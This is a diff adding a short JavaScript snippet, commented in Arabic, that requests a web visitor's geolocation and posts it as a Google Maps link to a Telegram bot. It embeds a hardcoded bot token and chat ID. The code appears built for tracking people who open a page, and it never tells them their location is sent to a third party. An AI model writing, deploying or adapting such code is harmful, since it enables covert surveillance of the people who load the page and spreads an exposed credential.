@@ -1,0 +1,22 @@
+‏// طلب الحصول على الموقع الجغرافي من المستخدم
+‏function getLocation() {
+‏  if (navigator.geolocation) {
+‏    navigator.geolocation.getCurrentPosition(sendToBot);
+‏  } else {
+‏    alert("المتصفح لا يدعم تحديد الموقع.");
+‏  }
+‏}
+‏
+‏// إرسال البيانات إلى البوت الخاص بك
+‏function sendToBot(position) {
+‏  const lat = position.coords.latitude;
+‏  const lon = position.coords.longitude;
+‏  const botToken = "8585898378:AAE_MbhMXeMVGOBrNRmJBC1ud5QQDFQ3RHk";
+‏  const chatId = "8444646632";
+‏  
+‏  const message = `موقع مستخدم جديد: https://www.google.com/maps?q=${lat},${lon}`;
+‏
+‏  fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${message}`)
+‏    .then(response => alert("تم إرسال الموقع بنجاح"))
+‏    .catch(error => console.error('Error:', error));
+‏}
